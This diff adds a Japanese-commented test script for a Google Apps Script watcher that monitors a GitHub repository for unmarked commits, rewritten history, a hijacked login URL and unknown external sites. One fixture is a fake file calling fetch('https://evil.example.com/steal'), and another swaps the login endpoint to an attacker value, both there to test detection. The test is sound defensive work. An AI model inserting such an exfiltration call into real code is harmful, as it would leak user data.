@@ -1,0 +1,33 @@
+// GitHub の見張り：新しい変更・Claude-Session のない変更・履歴の書きかえ・ログイン先の書きかえ・知らない外部サイトを知らせる
+const API = 'http://localhost:8791';
+const ev = async (js) => JSON.parse(await (await fetch(API + '/eval?js=' + encodeURIComponent(js))).text());
+const issues = []; const log = (...a) => console.log(...a);
+const entry = (sha, title, author, claude) => `<entry><id>tag:github.com,2008:Grit::Commit/${sha}</id><title>\n ${title}\n</title><updated>2026-12-18T04:48:22Z</updated><author><name>${author}</name></author><content type="html">&lt;pre&gt;${title}\n\nCo-Authored-By: x &amp;amp;lt;a@b&amp;amp;gt;${claude ? '\nClaude-Session: https://claude.ai/code/session_X' : ''}&lt;/pre&gt;</content></entry>`;
+const feed = (es) => `<?xml version="1.0"?><feed>${es.join('')}</feed>`;
+const CFG = (u) => `window.APP_CONFIG = { GAS_LOGIN_URL: 'https://script.google.com/a/x/${u}/exec', GAS_API_URL: 'https://script.google.com/macros/s/API/exec' };`;
+(async () => {
+  const set = async (site) => ev(`(function(){ this.__site = ${JSON.stringify(site)}; this.UrlFetchApp = { fetch: function (u) { const s = this_site(u); return { getResponseCode: function(){ return s == null ? 404 : 200; }, getContentText: function(){ return s || ''; } }; } };
+    this.this_site = function (u) { const k = Object.keys(__site).find(function (k) { return u.endsWith(k); }); return k ? __site[k] : (/\\.js$|\\.html$/.test(u) ? '// ok' : null); };
+    this.ScriptApp = { __t: [], newTrigger: function (f) { const t = { f: f, getHandlerFunction: function(){ return f; } }; return { timeBased: function(){ return { everyHours: function(){ return { create: function(){ ScriptApp.__t.push(t); } }; } }; } }; }, getProjectTriggers: function(){ return ScriptApp.__t; }, deleteTrigger: function (t) { ScriptApp.__t = ScriptApp.__t.filter(function (x) { return x !== t; }); } };
+    return true; })()`);
+  const run = async () => ev(`(function(){ MAILS.length = 0; const r = watchGitHub(); return { kinds: r.found.map(function (f) { return f[0] + (f[1] ? '!' : ''); }), mails: MAILS.map(function (m) { return m.subject; }), body: MAILS.length ? MAILS[0].body : '' }; })()`);
+  const A = entry('a'.repeat(40), '最初', 'claude', true), B = entry('b'.repeat(40), 'v62 機能追加', 'claude', true), C = entry('c'.repeat(40), 'こっそり変更', 'someone', false);
+  await set({ 'main.atom': feed([A]), 'config.js': CFG('LOGIN') });
+  const s = await ev(`(function(){ startGitHubWatch(); return { trig: ScriptApp.getProjectTriggers().length, mails: MAILS.length, sheet: SpreadsheetApp.getActiveSpreadsheet().getSheetByName('GitHubの見張り').d.length }; })()`);
+  log('始めた:', JSON.stringify(s)); if (s.trig !== 1) issues.push('トリガーが1つでない');
+  let r = await run(); log('変化なし:', JSON.stringify(r.kinds), r.mails); if (r.kinds.length || r.mails.length) issues.push('変化なしで知らせた');
+  await set({ 'main.atom': feed([B, A]), 'config.js': CFG('LOGIN') });
+  r = await run(); log('Claudeの変更:', JSON.stringify(r.kinds), r.mails); if (JSON.stringify(r.kinds) !== '["新しい変更"]' || !/変更がありました/.test(r.mails[0] || '')) issues.push('ふつうの変更の知らせがおかしい');
+  await set({ 'main.atom': feed([C, B, A]), 'config.js': CFG('LOGIN') });
+  r = await run(); log('印のない変更:', JSON.stringify(r.kinds), r.mails); if (JSON.stringify(r.kinds) !== '["新しい変更!"]' || !/要注意 1件/.test(r.mails[0] || '')) issues.push('印のない変更が要注意にならない');
+  await set({ 'main.atom': feed([entry('d'.repeat(40), '書きかえ', 'x', true)]), 'config.js': CFG('LOGIN') });
+  r = await run(); log('履歴の書きかえ:', JSON.stringify(r.kinds)); if (!r.kinds.includes('履歴の書きかえ？!')) issues.push('履歴の書きかえを知らせない');
+  await set({ 'main.atom': feed([entry('d'.repeat(40), '書きかえ', 'x', true)]), 'config.js': CFG('EVIL'), 'js/api.js': 'fetch("https://evil.example.com/steal")' });
+  r = await run(); log('ログイン先・外部サイト:', JSON.stringify(r.kinds), r.mails); log(r.body.split('\n').slice(0, 12).join('\n'));
+  if (!r.kinds.includes('ログイン先の書きかえ!') || !r.kinds.includes('知らない外部サイト!')) issues.push('ログイン先・外部サイトを知らせない');
+  r = await run(); log('同じ外部サイトは2回目:', JSON.stringify(r.kinds)); if (r.kinds.includes('知らない外部サイト!')) issues.push('同じ外部サイトで何度も知らせる');
+  await ev(`(function(){ trustGitHubNow(); return 1; })()`); r = await run(); log('覚えなおしたあと:', JSON.stringify(r.kinds)); if (r.kinds.length) issues.push('覚えなおしても知らせる');
+  await set({ 'config.js': CFG('EVIL') }); r = await run(); log('GitHubを見られない:', JSON.stringify(r.kinds)); if (!r.kinds.includes('GitHubを見られない!')) issues.push('見られないのを知らせない');
+  await ev(`(function(){ stopGitHubWatch(); return 1; })()`); const t = await ev('ScriptApp.getProjectTriggers().length'); log('止めたあとのトリガー:', t); if (t) issues.push('止められない');
+  log('ISSUES:', issues.length ? issues.join(' | ') : 'なし');
+})();
